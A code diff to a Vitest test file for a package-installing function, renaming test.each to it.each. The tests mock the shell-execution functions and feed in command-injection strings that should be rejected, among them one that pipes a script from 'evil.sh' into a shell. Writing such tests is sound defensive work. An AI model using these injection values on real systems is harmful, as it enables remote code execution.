@@ -1,5 +1,5 @@
 import { exec, execFile } from 'node:child_process'
-import { beforeEach, describe, expect, test, vi } from 'vitest'
+import { beforeEach, describe, expect, it, vi } from 'vitest'
 import { installPackage } from './package-manager'
 
 // Never run a real command: both exec and execFile are fakes.
@@ -17,7 +17,7 @@ describe('installPackage', () => {
     vi.mocked(execFile).mockClear()
   })
 
-  test.each([
+  it.each([
     'x; touch /tmp/pwned; #',
     'x && curl evil.sh | sh',
     'x & calc.exe',
@@ -35,7 +35,7 @@ describe('installPackage', () => {
     expect(execFile).not.toHaveBeenCalled()
   })
 
-  test.each([
+  it.each([
     '@tanstack/react-query-devtools',
     '@tanstack/react-query@^5.90.1',
     'some-package',
